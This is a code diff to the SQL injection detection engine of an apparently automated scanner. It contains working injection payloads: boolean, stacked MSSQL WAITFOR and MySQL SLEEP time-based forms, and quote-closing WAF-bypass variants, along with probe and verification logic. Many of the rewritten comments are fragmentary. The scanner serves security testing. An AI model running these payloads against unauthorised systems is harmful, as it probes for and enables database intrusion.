@@ -18,7 +18,7 @@ from vulnclaw.core.settings import settings
 from vulnclaw.core.utils import (
     build_attack_url, async_get, is_timeout_result,
 )
-from vulnclaw.engines.base import BaseEngine, _parse_response, is_server_output
+from vulnclaw.engines.base import BaseEngine, _parse_response, is_server_output, find_signature_outside_payload
 from vulnclaw.engines.base import classify_payload_family, WafBlockTracker
 from vulnclaw.core.stats import welch_significant, mean_of
 from typing import Dict, List, Optional, Tuple
@@ -28,41 +28,25 @@ from .web_engines_shared import (
     _WAF_BLOCK_BAIL,
 )
 
-# P1-15b：同参数连续"不稳定响应"（0/429/5xx，含被反制封禁判定为 status 0）
-# 达到该次数即停止后续 payload——目标不合作时继续全量检测只是空转。
+# P1-15b: Continuous 'unstable response' with the same parameters (0/429/5xx, including those blocked and banned as status 0)
 _UNSTABLE_BAIL = 2
 
 
-# P1-15b：DB 指纹探测连续多少次"响应与基线无相似"就提前放弃（目标不合作）
 _FINGERPRINT_UNHELPFUL_BAIL = 3
 
 
-# 2026-10-21 修（引擎在预算内自收口并返回部分结果）
 # ----------------------------------------------------
-# 编排层（phases_executor._execute_engine_check）给每个引擎套 engine_task_timeout_s
-# （默认 90s）的 asyncio.wait_for，超时即**整份结果丢弃**（已确认的 finding 也没了）。
-# 本模块的三个注入引擎（SQLi / CMDI / NoSQL）统一按下面这套口径自收口：
-#   1) deadline 来自编排层 kwargs（缺失时自给 engine_task_timeout_s）；
-#   2) 每个 HTTP 请求的 timeout = min(base_timeout, max(1.0, 剩余预算))；
-#   3) 预算耗尽时**保留已确认的 finding** 并返回，不整份丢弃；
-#   4) 前期成本阶段（参数探针 / DB 指纹）在预算不足时跳过 —— 它们本身不产生判定
-#      结论（probe_param 恒 True；指纹失败只降级为 "All"），跳过不改变判据，只省请求。
+# (Default 90s) asyncio.wait_for, timeout results in **discard the entire result** (confirmed findings are also lost).
+# 3) Retain confirmed findings when the budget is exhausted and return, do not discard the entire set;
+# Conclusion (probe_param is always True; fingerprint failure only downgrades to "All"), skip unchanged criteria, only save requests.
 _BUDGET_RESERVE_S = 3.0
 _BUDGET_MIN_TIMEOUT_S = 1.0
-# 最低可行预算：剩余预算低于此值时，最多只够跑 1~2 次请求（引擎每次请求的
-# 自身 CPU 开销约 10~30ms），主循环的确认点几乎必然落在 deadline 之后 ⇒
-# 继续发请求只是空转，且外层 wait_for 会把整轮砍掉 ⇒ 入口直接返回。
 _BUDGET_MIN_VIABLE_S = 0.5
-# 带外盲注的最低预算：剩余预算低于此值时连一次回环等待都跑不完，直接放弃。
 _BUDGET_MIN_OOB_S = 8.0
-# 单轮带外回环等待上限（秒），避免抢掉外层 wait_for 的时间片。
 _OOB_MAX_WAIT_S = 12
-# 2026-10-21（capgap）：带外回环要占用的**请求额度**（从带内 max_payloads 里预留，
-#   不是额外追加）。此前带外在带内 8 发之外再加 4 发，负例端点实测 12 发，突破
-#   tests/test_engines_core.py 的「负例请求 <= 10」预算护栏 —— 带外是判定手段
-#   而不是额外特权，必须与带内共用同一份请求预算。
+# Not an extra privilege, must share the same request budget with in-band.
 _OOB_RESERVE_SLOTS = 2
-# 带内探针的最低保留额度：额度小到连带内都跑不起来时，宁可不做带外。
+# Minimum retained quota for in-band probe: so small that even in-band cannot run, it is better not to do out-of-band.
 _BUDGET_MIN_INBAND = 2
 
 
@@ -108,17 +92,9 @@ def _converge_timeout(base_timeout, budget_left: float) -> float:
     return min(base, max(_BUDGET_MIN_TIMEOUT_S, left))
 
 
-# 2026-11-08（D1）：快失败探针选取 —— 独立成模块级纯函数，可被测试直接断言。
-# 缺陷原状：时间探针"找到第一条就 break" ⇒ 恒为 payloads 里第一条时间形态（MSSQL 的
-#   堆叠 WAITFOR）；MySQL/PostgreSQL 目标不认它，立刻返回 ⇒ 拿不到延时信号。布尔对
-#   "见到 1=2 就 break" ⇒ 而 payloads[:2] 本身就是 OR 真/假 对 ⇒ AND 族一条都收不进来；
-#   被 WAF 拦 " or " 的目标上 OR 族直接 403 ⇒ 快失败在任何布尔形态上都拿不到信号 ⇒
-#   下方 `if not _any_signal: return None` ⇒ 全量检测（含 A/B 复核）永不执行。
-# 实测 hard_lab /time_blind（只认 sleep/benchmark）：旧探针集 0/4 命中（0.47~0.51s），
-#   把 `1 AND SLEEP(5)` 挪进探针集后 2/2 命中（8.49s / 8.52s）——判据 `_probe_elapsed >= 1.5`
-#   无罪，坏的是"发给目标的是哪一种方言"。
+# 2026-11-08 (D1): Fast failure probe selection — become a module-level pure function, can be directly asserted by the test.
+# Directly 403 on the target blocked by WAF with " or " and the OR group directly, fast failure cannot get a signal in any boolean form ⇒
 _TIME_PROBE_KEYS = ('SLEEP(', 'PG_SLEEP(', 'WAITFOR DELAY', 'DBMS_LOCK.SLEEP')
-# 已识别数据库 → 优先方言。字典里没有的库（含 'All'）走双向兜底。
 _DB_TIME_PREF = {
     'MySQL': ('SLEEP(',),
     'PostgreSQL': ('PG_SLEEP(',),
@@ -126,15 +102,13 @@ _DB_TIME_PREF = {
     'SQL Server': ('WAITFOR DELAY',),
 }
 _FALLBACK_TIME_PREF = ('SLEEP(', 'WAITFOR DELAY')
-# 布尔族：OR / AND 各保真、假一对。OR 族优先（payloads[:2] 已含），
-# AND 族补齐 —— 拦 " or " 的 WAF 上 OR 族必 403，只有 AND 能落地。
 _BOOL_PAIRS = (
     (' OR 1=1', ' OR 1=2'),
     ('AND 1=1', 'AND 1=2'),
     ('AND 1=2', 'AND 1=1'),
     ('1=1', '1=2'),
 )
-# 探针总数上限：快失败是"要不要进全量"的优化，本身不能变成一次全量扫描。
+# Probe total limit: Quick failure optimization for 'whether to enter full scan', itself cannot become a full scan.
 _FAST_FAIL_MAX_PROBES = 6
 
 
@@ -162,7 +136,7 @@ def select_fast_fail_probes(
             continue
         if (_p, _d) not in time_probes:
             time_probes.append((_p, _d))
-    # 稳定排序：本库方言在前，其余按原始顺序兜底（不认方言的目标也不能一条都不发）
+    # Stable sorting: This library dialect first, others as original order as a fallback (even for non-dialect targets, none should be sent).
     time_probes.sort(
         key=lambda pd: 0 if any(k in str(pd[0]).upper() for k in pref) else 1
     )
@@ -187,7 +161,6 @@ def select_fast_fail_probes(
     return probes[:max(1, int(limit or _FAST_FAIL_MAX_PROBES))]
 
 # ============================================================
-# SQLiEngine（修复：指纹缓存 + 时间盲注基线）
 # ============================================================
 class SQLiEngine(BaseEngine):
     """SQL注入检测引擎 - 修复版 v3.1"""
@@ -203,8 +176,8 @@ class SQLiEngine(BaseEngine):
     FINGERPRINT_CACHE_TTL = 300
     NORMAL_RESP_REFRESH_INTERVAL = 60
     SQL_PARAM_BLACKLIST = ("nreum", "newrelic")
-    # 高辨识度 SQL 报错短语；仅这些才判为报错，避免把页面里 "SQL Injection" 链接、
-    # 数据库名提及等静态内容误判（曾导致 DVWA 首页刷 11 条报错注入误报）。
+    # High recognition SQL error phrases; only these are considered errors, to avoid misjudging static content like
+    # Database name mentions as errors (had caused 11 false positive error injection reports on DVWA homepage).
     SQL_ERROR_PHRASES = (
         "you have an error in your sql syntax",
         "sql syntax error",
@@ -225,7 +198,7 @@ class SQLiEngine(BaseEngine):
         "mysql server has gone away",
         "odbc driver",
         "db2 sql error",
-        # SQLite / 通用报错特征（Python/PHP/Node 应用大量使用 SQLite，原短语表漏覆盖）
+        # SQLite/General error characteristics (Python/PHP/Node applications widely use SQLite, original phrase table missed coverage).
         "sqlite error",
         "sqlite3.operationalerror",
         "sqlite_exception",
@@ -253,37 +226,23 @@ class SQLiEngine(BaseEngine):
 
     COMMON_PAYLOADS = [
         # ========================================================
-        # 2026-11-08 修（数值型注入漏报）—— 顺序即优先级：
-        # `_get_payloads_for_db` 末尾是 `unique[:max_count]`，而
-        # `self.max_payloads = 20` ⇒ **列表尾部会被直接截掉**，
-        # 于是"放进去"≠"会被发出去"。所以数值型形态必须占头部。
+        # 2026-11-08 Fix (numeric injection missed) - Order is priority: 'putting in' does not equal 'sent out'.
+        # Therefore, numeric form must be at the beginning.
         # ========================================================
-        # 原表全是"引号闭合型"（1' AND 1=1 / 1'1 …）。对**数值型**参数
-        # （?id=1 直接拼进 SQL）引号会让语句报错、响应被吞成空 body
-        # （实测 /ReadNews.aspx?id=1 返回 200 但 len=0）⇒ 无差分无回显，
-        # 布尔判据全部落空。
-        # ⚠️ 另一处坑：`build_attack_url` 是**替换**参数值而不是追加，
-        # 所以 payload 必须自带前导数字（`1 OR 1=1`），
-        # 写成 `OR 1=1` 会被拼成 `id=OR+1%3D1` → 参数失效 → len=0。
-        # 实测（id=1 基线 13528B / id=2 基线 30614B）：
-        #   id=1 OR 1=1   → 22936   id=1 OR 1=2  → 13528   ← 差分成立
-        #   id=2 AND 1=1  → 30644   id=2 AND 1=2 → 13534   ← 差分成立
-        #   id=1 AND 1=1  → 13534   （与基线同长，此对在本目标无差分）
+        # (?id=1 Directly concatenated into SQL) Quotes cause the statement to error and the response to be swallowed into an empty body
+        # ⚠️ Another pitfall: `build_attack_url` **replaces** parameter values instead of appending,
+        # Therefore, the payload must have a leading number (`1 OR 1=1`),
         ("1 OR 1=1", "数值布尔真(OR,基线上)"),
         ("1 OR 1=2", "数值布尔假(OR,基线上)"),
         ("2 AND 1=1", "数值布尔真(AND,基线上)"),
         ("2 AND 1=2", "数值布尔假(AND,基线上)"),
         ("1 AND 1=1", "数值布尔真(AND,基线下)"),
         ("1 AND 1=2", "数值布尔假(AND,基线下)"),
-        # 数值参数的堆叠时间注入：引号形态 `1' WAITFOR DELAY '0:0:5'--`
-        # 在数值参数上直接报错（body 为空），分号堆叠形态实测 +5.3s 稳定复现
-        # （5495~5651ms vs 对照 865ms）。
+        # Directly errors on numeric parameters (body is empty), stacked form tested +5.3s stable reproduction
         ("1;WAITFOR DELAY '0:0:5'--", "MSSQL堆叠时间(数值参数)"),
         ("1;WAITFOR DELAY '0:0:0'--", "MSSQL堆叠时间对照"),
         ("1 AND SLEEP(5)", "MySQL时间盲注(数值参数)"),
         ("1 AND SLEEP(0)", "MySQL时间盲注对照(数值参数)"),
-        # ---- 以下为引号闭合型（字符串型参数用），保持在 20 条截断线内 ----
-        # 无特征布尔对（WAF 绕过，线2.1）：不含 union/--/*/#/' or '
         ("1'1", "数字自逆布尔"),
         ("1'2", "数字自逆布尔对比"),
         ("1'OR 1=1", "无空格OR布尔"),
@@ -442,13 +401,10 @@ class SQLiEngine(BaseEngine):
 
         _unhelpful = 0
         for fp_payload, possible_dbs in finger_payloads:
-            # P1-15b：目标不合作（WAF/限流/封禁 → 响应与基线毫无相似）时，
-            # 继续跑满 6 个指纹 payload 只是空转放大请求量，连续无信息即停。
+            # P1-15b: When the target is uncooperative (WAF/limiting/blocking → response has no similarity with baseline)
             if _unhelpful >= _FINGERPRINT_UNHELPFUL_BAIL:
                 logger.debug(f"[{self.name}] 指纹探测连续 {_unhelpful} 次无有效响应，提前终止")
                 break
-            # 2026-10-21：指纹探测是**前期成本**阶段 —— 预算不足时直接放弃指纹
-            # （降级为 "All"，判据不变），不再发请求、也不挂长请求。
             if _budget_remaining(deadline) <= 0:
                 logger.debug(f"[{self.name}] 指纹阶段预算耗尽，放弃数据库指纹（降级为 All）")
                 break
@@ -603,9 +559,7 @@ class SQLiEngine(BaseEngine):
 
     def _generate_reverse_payload(self, payload: str) -> Optional[str]:
         for pattern, replacement in [
-            # 线2.1 WAF 绕过无特征布尔对：精确逆。
-            # 必须置于 "1=1"/"1=2" 等泛化 pattern 之前（"1'OR 1=1" 内含 "1=1"）；
-            # 数字兜底会把真命题合成真命题（1'1→2'2），故先精确匹配。
+            # Must be placed before generalized patterns like "1=1"/"1=2" ("1'OR 1=1" contains "1=1");
             ("1'OR 1=1", "1'OR 1=2"),
             ("1'OR 1=2", "1'OR 1=1"),
             ("1'1", "1'2"),
@@ -633,11 +587,7 @@ class SQLiEngine(BaseEngine):
                     return payload.replace(last, new_val, -1)
                 except Exception:  # noqa: BLE001
                     logger.debug("suppressed exception (engine audit)")
-        # 准确率修复：无法构造"真逆"时返回 None，而不是返回 "'"。
-        # 旧版对单引号/双引号探测 payload 返回 "'" 作 B 样本，A/B 变成
-        # '"' vs "'" 两种不同语法探测——回显/报错型目标（httpbin）天然不同，
-        # 布尔盲注 A/B 验证因此大量假阳性。返回 None 后调用方跳过 A/B，
-        # 仅在差异足够大（>30%）时报"疑似"，不再声称"验证通过"。
+        # Different syntax detection between '"' and "'": echo/error-based targets (httpbin) are inherently different;
         return None
 
     async def _verify_time_based(
@@ -662,12 +612,7 @@ class SQLiEngine(BaseEngine):
         （如 0.3s 的"显著差异"）不进报告。保留两条旧语义兜底：
         ①注入请求超时而对照正常 → 强信号；②样本不足 → 旧单次判据（fail-safe）。
         """
-        # 基线 1 次：只用于 fail-safe 兜底阈值。多次采样必须留给"疑似命中"
-        # 的目标 —— 对抗性测试对无效目标的请求数有硬上限（如 500/WAF 页 ≤16），
-        # 无差别加采样会把请求预算打爆。
-        # 2026-10-20：时间盲注是物理慢的那一段（3×基线 + 2×注入 + 2×对照，单次注入就
-        # sleep_seconds 秒）。没有预算就不做 —— 返回 (False, 0.0) 让上层按"非时间型命中"
-        # 继续既有判据，而不是把整轮预算耗光后被外层 wait_for 砍掉全部结果。
+        # Baseline 1 time: Used only for fail-safe safety threshold. Multiple sampling must be left for "potential hits";
         _left = _budget_remaining(deadline)
         if deadline is not None and _left <= 0:
             self.log_debug(f"时间盲注验证预算耗尽（{param}），跳过（物理慢段最后做）")
@@ -688,8 +633,6 @@ class SQLiEngine(BaseEngine):
         url_no_sleep = build_attack_url(url, param, payload_no_sleep, parsed_query)
 
         try:
-            # ---- 第一轮：单次 A/B 快速判据（旧逻辑，零额外开销）----
-            # 无效目标（正常页/500/WAF）在此止步，请求数与改动前一致。
             treatment: List[float] = []
             control: List[float] = []
             t0 = time.time()
@@ -698,7 +641,7 @@ class SQLiEngine(BaseEngine):
                 timeout=_converge_timeout(sleep_seconds + 5, _budget_remaining(deadline)),
                 no_retry=True,
             )
-            # 见 docs/records/incidents/2026-09-30-async-get-timeout-status-zero.md —— 超时是**返回值** status=0 而非异常，故必须显式判定（改前的 `except asyncio.TimeoutError` 恒不可达）。此处保留原「截断观测：超时≈很慢」语义。
+            # See docs/records/incidents/2026-09-30-async-get-timeout-status-zero.md —— Timeout is the **return value** status=0, not an exception, hence explicit determination is required (the previous `excep...
             treatment.append(
                 float(sleep_seconds + 4) if is_timeout_result(_r_sleep) else time.time() - t0
             )
@@ -712,17 +655,15 @@ class SQLiEngine(BaseEngine):
 
             quick_diff = mean_of(treatment) - mean_of(control)
             if quick_diff <= threshold:
-                return False, quick_diff  # 快速排除：不做统计采样
+                return False, quick_diff
 
-            # ---- 第二轮：疑似命中 → 补 1 组样本做 Welch 检验 ----
-            # 单次网络尖峰（TLS 握手/代理冷启动）能越过快速判据，但撑不过统计检验。
             t0 = time.time()
             _r_sleep2 = await async_get(
                 url_sleep, session=session,
                 timeout=_converge_timeout(sleep_seconds + 5, _budget_remaining(deadline)),
                 no_retry=True,
             )
-            # 同第一轮：超时是返回值，显式判定（原 `except asyncio.TimeoutError` 恒不可达）。
+            # Same as the first round: Timeout is the return value, and explicit determination is required (the original `except asyncio.TimeoutError` was never reachable).
             treatment.append(
                 float(sleep_seconds + 4) if is_timeout_result(_r_sleep2) else time.time() - t0
             )
@@ -736,18 +677,14 @@ class SQLiEngine(BaseEngine):
 
             diff = mean_of(treatment) - mean_of(control)
 
-            # 旧语义兜底①：注入请求超时（延迟≥timeout）而对照组正常 → 强信号
+            # Old semantics fallback 1: Injection request timeout (delay >= timeout) and control group is normal → strong signal
             if any(t >= sleep_seconds + 3 for t in treatment) and \
                     control and mean_of(control) < max(2.0, sleep_seconds * 0.5):
                 return True, diff
 
             sig, t_val = welch_significant(treatment, control)
-            # 实用差值用**绝对下限**：不能用 sleep_seconds 折算 ——
-            # sleep_seconds 是调用方传的"期望注入时长"（默认 5s），而 payload
-            # 实际生效时长由目标决定（实测靶机是 2s 门限），按它折算会漏报。
             if sig and diff >= 1.5:
                 return True, diff
-            # 旧语义兜底②：统计不可判定（t=0，如两组无差异/样本异常）→ 退回旧判据
             if t_val == 0.0 and diff > threshold:
                 return True, diff
             return False, diff
@@ -765,22 +702,15 @@ class SQLiEngine(BaseEngine):
         session,
         **kwargs
     ) -> Optional[Dict]:
-        # 2026-10-20 修（Bundle 子超时丢结果）：编排层（phases_executor._execute_engine_check）
-        # 会给每个引擎套 engine_task_timeout_s（默认 90s）的 wait_for，超时即 return None
-        # ⇒ 该引擎本轮**已确认的 finding 全部被丢弃**。SQLi 的请求计划结构上必然 >90s
-        # （负向最坏 ~135s / 正向最坏 ~405s），所以历史上 25 次调用里 18 次跑满 90s 被砍。
-        # 改法：编排层把墙钟 deadline 灌进 kwargs，本引擎按阶段自己提前收口，
-        # 返回**已确认**的 finding，而不是被外层整轮 wait_for 砍掉。
-        # 2026-10-21：统一走模块级预算口径（见文件头注释）。
+        # 2026-10-20 Fix (Bundle sub-timeout drops result): Orchestration layer (phases_executor._execute_engine_check)
+        # It will wrap each engine with a wait_for using engine_task_timeout_s (default 90s), timeout returns None
+        # (Negative worst ~135s / Positive worst ~405s), so historically, 18 out of 25 calls ran full 90s and were cut.
         _deadline = _resolve_deadline(kwargs)
 
         def _budget_left() -> float:
             """剩余预算（秒）。<=0 表示已无预算，调用方必须立即收口。"""
             return _budget_remaining(_deadline)
 
-        # 2026-10-21：入口预算门 —— deadline 已过（或预算低到跑不出任何确认点）
-        # 就立刻返回，**不发任何请求**（此时还没有任何已确认结论，
-        # 外层 wait_for 砍掉也不损失结果）。
         if _budget_left() < _BUDGET_MIN_VIABLE_S:
             self.log_debug(
                 f"预算不足（剩 {_budget_left():.2f}s），直接跳过 SQLi 检测"
@@ -809,9 +739,7 @@ class SQLiEngine(BaseEngine):
 
         _normal_status, _normal_text = normal_resp[0], normal_resp[1] if normal_resp[1] else ""
 
-        # 2026-10-21：参数探针 / DB 指纹属**前期成本**阶段（本身不产生判定结论）——
-        # 预算不足时直接跳过进 payload 主循环：probe_param 恒 True（fail-open），
-        # 指纹失败只降级为 "All"（payload 集合更大，判据不变）。
+        # Fingerprint failure only degrades to "All" (larger payload set, criteria unchanged).
         db_type, db_identified = "All", False
         if _budget_left() < _BUDGET_RESERVE_S:
             self.log_debug(
@@ -835,30 +763,23 @@ class SQLiEngine(BaseEngine):
         if kwargs.get('enable_obfuscation', self.enable_obfuscation):
             payloads = self.obfuscate_payloads(payloads, level=1)
 
-        # 优化3: 快失败 —— 先用少量探针判断该参数是否值得全量 payload 检测。
-        # 安全约束：探针必须覆盖 error-based + boolean-based + time-based 三类特征，
-        # 任一命中（响应差异 / SQL 报错 / 明显延时）都继续全量检测，避免漏掉盲注。
-        # 2026-10-21：预算不足时不跑快失败探针门（探针本身不产生结论，
-        # 只是"要不要进全量"的优化）⇒ 直接进主 payload 循环，省掉 3 发探针。
+        # Optimization 3: Fast failure — first use a few probes to determine if full payload detection is worth it.
+        # Security constraint: Probes must cover error-based + boolean-based + time-based features,
+        # Any hit (response difference / SQL error / obvious delay) continues full detection to avoid missing blind spots.
+        # 2026-10-21: Do not run fast failure probe gate (probes themselves do not produce conclusions,
+        # just an optimization for whether to enter full payload) ⇒ directly enter the main payload loop, saving 3 probes.
         _run_fast_fail = (
             settings.sqli_fast_fail
             and len(payloads) > 5
             and _budget_left() >= _BUDGET_RESERVE_S
         )
         if _run_fast_fail:
-            # 2026-11-08 修（D1）：探针选取抽到模块级 select_fast_fail_probes()，
-            # 缺陷与实测数据见该函数上方注释；此处只保留调用点。
+            # Comments on defects and test data are above the function; only the call point is retained here.
             probes = select_fast_fail_probes(payloads, db_type)
             _any_signal = False
             _probe_budget_out = False
             for _probe_payload, _probe_desc in probes:
-                # 2026-10-20：探针单发只要 10/20s，但 3 个探针叠上前面的 fingerprint
-                # 就可能吃掉整轮预算。没有预算则**不再新增请求**，等价于"该探针无信号"，
-                # 落到下方既有的 `if not _any_signal: return None` 路径（判据不变）。
                 if _budget_left() <= 0:
-                    # 2026-10-21：探针阶段预算耗尽 ⇒ **不**按"无信号"直接 return None
-                    # （那会白丢主循环本可确认的 finding）⇒ 跳出探针循环，
-                    # 继续走主 payload 循环（那里有确认点）。
                     self.log_debug(f"探针阶段预算耗尽（{param}），跳出探针阶段继续主 payload 循环")
                     _probe_budget_out = True
                     break
@@ -879,14 +800,13 @@ class SQLiEngine(BaseEngine):
                     if not (isinstance(_probe_resp, tuple) and len(_probe_resp) >= 2):
                         continue
                     _p_status, _p_text = _probe_resp[0], _probe_resp[1] or ""
-                    # 不稳定响应不作为信号，也不作为否定依据
                     if _p_status in (0, 429) or _p_status >= 500:
-                        # 例外①：含 SQL 报错特征（error-based 注入常以 500 返回 DB 错误）
-                        # 应视为命中信号；否则报错注入在探针阶段就被快失败，永远漏检。
+                        # Exception 1: Contains SQL error features (error-based injection often returns DB error with 500 status code).
+                        # Should be considered a hit signal; otherwise, error-based injection fails quickly during the probe phase and is never detected.
                         if self._has_sql_error(_p_text):
                             _any_signal = True
                             break
-                        # 例外②（时间盲注漏检的最后一环）：**时间型探针超时** —— 见 docs/records/incidents/2026-09-30-async-get-timeout-status-zero.md。超时是**返回 status=0** 而非抛异常 ⇒ 若在此直接 continue，下方 `_is_time_probe and _probe_elapsed >= 1.5` 永远评估不到该探针 ⇒ 快失败 return None ⇒ 全量检测永不执行。超时本身就是"延迟≥阈值"的最强信号。
+                        # Exception 2 (last link in time-based blind injection undetected): **Time probe timeout** - see docs/records/incidents/2026-09-30-async-get-timeout-status-zero.md. Timeout is **status=0 return** n...
                         if _is_time_probe and _probe_elapsed >= 1.5:
                             _any_signal = True
                             break
@@ -895,11 +815,10 @@ class SQLiEngine(BaseEngine):
                         _any_signal = True
                         break
                     if _is_time_probe and _probe_elapsed >= 1.5:
-                        _any_signal = True  # 疑似时间盲注，继续全量检测
+                        _any_signal = True
                         break
-                    # 短响应差异天然被压缩（如 "1 row: id=1" vs "2 rows returned"
-                    # diff≈0.13），用更低阈值避免漏判布尔/报错注入的快失败信号
-                    # （否则快失败误判“无差异”直接 return None，全量检测永不执行 → SQLi 漏检）。
+                    # diff≈0.13), use a lower threshold to avoid misjudging quick fail signals of boolean/error-based injection.
+                    # Otherwise, quick fail misjudges 'no difference' and directly returns None, full scan never executed → SQLi undetected.
                     _fast_thr = 0.1 if (len(_normal_text) < 50 or len(_p_text) < 50) else 0.15
                     _has_diff, _diff = self.has_response_diff(
                         normal_resp,
@@ -912,8 +831,7 @@ class SQLiEngine(BaseEngine):
                 except Exception:  # noqa: BLE001
                     continue
 
-            # 2026-10-21：探针阶段**未跑完**（预算耗尽）时不能按"无信号"收口 ——
-            # 判据不变的前提是"探针确实跑完且都无差异"⇒ 预算中断时继续主 payload 循环。
+            # Criteria remain unchanged on the premise that 'the probe has indeed run and all are without difference' ⇒ Continue main payload loop when budget is interrupted.
             if not _any_signal and not _probe_budget_out:
                 self.log_debug(
                     f"参数 {param} 快失败：{len(probes)} 个探针（含布尔/时间盲注）"
@@ -923,12 +841,11 @@ class SQLiEngine(BaseEngine):
 
         compliant = kwargs.get('compliant', False)
 
-        # 2026-10-21：已确认的 finding 存局部变量，break 后统一 return
-        # （预算耗尽时不再整份丢弃 —— 这正是本次修复的核心收益）。
         _confirmed: Optional[Dict] = None
+        # Many targets (ASP.NET custom error pages, etc.) return **common error pages** (no SQL error) with 500 status code.
+        # If the table scan is completed without confirming any finding, downgrade to report 'suspicious error-based injection (error page shape is the same).
+        _quote_500_evidence: Optional[Dict] = None
 
-        # 2026-11-09：WAF 阻断按 payload 族跟踪（同族被拦只放弃该族），
-        # 避免"只拦 OR 族"的 WAF 顺手丢掉 AND/quote/time 族的真洞。
         _waf_tracker = WafBlockTracker(family_bail=_WAF_BLOCK_BAIL)
         _payload_families = [classify_payload_family(_p) for _p, _ in payloads]
 
@@ -936,9 +853,7 @@ class SQLiEngine(BaseEngine):
             _fam = _payload_families[_idx]
             if _waf_tracker.exhausted(_fam):
                 continue
-            # 2026-10-20：分阶段收口的**主收益点**。_get_payloads_for_db 把 param 相关
-            # payload 前置，且布尔/报错类天然排在时间盲注类之前 ⇒ 预算耗尽时 break，
-            # 前面已判定的 finding 会正常 return，不被外层 wait_for 整轮砍掉。
+            # Payload is prefixed, and boolean/error-based are naturally ranked before time-based blind injection ⇒ Break when budget is exhausted.
             if _budget_left() <= 0:
                 self.log_debug(f"主 payload 循环预算耗尽（{param}），提前收口并返回已确认结果")
                 break
@@ -946,20 +861,18 @@ class SQLiEngine(BaseEngine):
                 await asyncio.sleep(1.0 / max(1, settings.rps))
 
             is_time_based = any(kw in payload.upper() for kw in ['SLEEP', 'PG_SLEEP', 'WAITFOR', 'DBMS_LOCK'])
-            # 2026-10-21：请求超时按剩余预算收敛（核心修复）。
+            # 2026-10-21: Request timeout converges to remaining budget (core fix).
             _base_timeout = 20 if is_time_based else settings.timeout
             timeout = _converge_timeout(_base_timeout, _budget_left())
-            # 超时若是被**预算截断**（timeout < base），那就不是「目标被 SLEEP 挂住」
-            # 的证据（本来要睡 5s，被我们主动砍短）⇒ 不能据此报时间盲注。
-            # 截断得**不狠**（≥ base 的一半，如 20s→12s）时语义仍成立：目标本来
-            # 要睡 5s，12s 超时照样说明它被挂住了 ⇒ 保留原判定。
+            # If timeout is due to **budget truncation** (timeout < base), it's not 'target is SLEEP hung'.
+            # Need to sleep for 5s, 12s timeout still indicates it's hung ⇒ Retain original judgment.
             _timeout_truncated = timeout < (_base_timeout / 2.0)
 
             attack_url = build_attack_url(url, param, payload, parsed_query)
 
             try:
                 start_time = time.time()
-                # 见 docs/records/incidents/2026-09-19-n2-5xx-retry-sqli-miss.md —— 5xx 是报错注入的**判定信号**而非瞬时故障；此前 no_retry 仅对时间型生效 ⇒ 每个报错 payload 被重试 3 轮、SQLi 全量检测累计 113s，撞上编排层 wait_for(120) 被杀后静默 return None。故注入请求一律不重试（另一半修复在 `core/scanner.py` 的 safe_request）。
+                # 5xx indicates an error-based SQL injection signal, not an instantaneous failure; no_retry previously only affected time-based retries ⇒ each error payload is retried 3 times, full SQLi detection accumulates 113s, and after being killed by wait_for(120) in the orchestration layer, it silently returns None. Therefore, injection requests should not be retried (the other half is fixed in `core/scanner.py`'s safe_request).
                 resp = await async_get(attack_url, session=session, timeout=timeout, no_retry=True)
                 elapsed = time.time() - start_time
 
@@ -969,7 +882,7 @@ class SQLiEngine(BaseEngine):
                     attack_status = 0
                     attack_text = ""
 
-                # 见 docs/records/incidents/2026-09-30-async-get-timeout-status-zero.md —— async_get 超时是**返回 status=0** 而非抛异常 ⇒ 原 `except asyncio.TimeoutError` 恒不可达；「状态码 0 就跳过」只在响应含 SQL 报错特征时才放行 ⇒ 时间盲注的最强信号（请求被 SLEEP 挂住）被当"响应不稳定"丢弃 ⇒ 目标挂死时静默漏检。故必须在跳过之前显式判定。
+                # async_get timeouts return status=0 instead of throwing exceptions ⇒ the original `except asyncio.TimeoutError` is never reached; 'skip if status code is 0' is only allowed when the response contains SQL error features ⇒ the strongest signal of time-based blind injection (requests hung by SLEEP) is discarded as 'response instability' ⇒ silent leak when the target hangs. Therefore, explicit determination must be made before skipping.
                 if is_timeout_result(resp):
                     if is_time_based and not _timeout_truncated:
                         _confirmed = {
@@ -989,25 +902,41 @@ class SQLiEngine(BaseEngine):
                         }
                         break
                     if is_time_based and _timeout_truncated:
-                        # 超时是我们自己按预算砍短造成的（本来要睡 5s，被截到 <5s）
-                        # ⇒ 不是「目标被 SLEEP 挂住」的证据 ⇒ 不报时间盲注（避免误报）。
+                        # The timeout is caused by us cutting it short within the budget (it was supposed to sleep for 5s, but it was cut to <5s).
                         self.log_debug(
                             f"请求超时但超时被预算截断（{timeout}s < {_base_timeout}s），"
                             f"按预算截断处理，不判时间盲注"
                         )
                     self.log_debug(f"请求超时: {attack_url}")
 
-                # 准确率修复：服务器错误/限流/连接失败（5xx/429/0）与 payload 无关，
-                # 差异来自错误页 → 跳过该 payload（不稳定目标会随机返回 502）。
-                # 例外：响应已含 SQL 报错特征（error-based 注入常以 500 返回 DB 错误），
-                # 不能当作不稳定跳过，必须落到下方报错注入判定（否则报错注入永远漏检）。
+                # Accuracy fix: server errors/throttling/connection failures (5xx/429/0) are unrelated to the payload.
+                # Exception: response already contains SQL error features (error-based injection often returns 500 for DB errors).
+                # It cannot be skipped as unstable, and it must fall into the following error-based injection judgment (otherwise, error-based injection will always be missed).
                 if attack_status in (0, 429) or attack_status >= 500:
                     if self._has_sql_error(attack_text):
-                        pass  # 含 SQL 报错特征 → 继续走下方报错注入判定
+                        pass  # If it contains SQL error features, continue with the following error-based injection judgment.
                     else:
                         self.log_debug(f"攻击响应不稳定 (状态码 {attack_status})，跳过 payload: {payload[:30]}")
-                        # P1-15b：目标持续不可达/限流（含反制封禁判定为 status 0）
-                        # → 继续全量检测只会空转放大请求量，达到阈值即停。
+                        # While attack payloads (quote/time family, etc.) trigger 5xx and have no SQL error features,
+                        if _quote_500_evidence is None and normal_resp[0] == 200 and attack_status >= 500:
+                            _quote_500_evidence = {
+                                'url': url,
+                                'parameter': param,
+                                'payload': payload,
+                                'type': 'SQL注入-疑似报错注入(错误页同形)',
+                                'severity': 'Low',
+                                'confidence': 'low',
+                                'engine_confidence': '低',
+                                'evidence': (
+                                    f'payload {payload!r} 触发 HTTP {attack_status}（基线 200）。'
+                                    f'响应为通用错误页（无 SQL 报错特征，错误细节被吞）；'
+                                    f'同参数后续 5xx 达 {_UNSTABLE_BAIL} 次阈值时带此证据退出。'
+                                ),
+                                'needs_manual': True,
+                                'method': 'error_probe_shape',
+                                'db_type': db_type,
+                            }
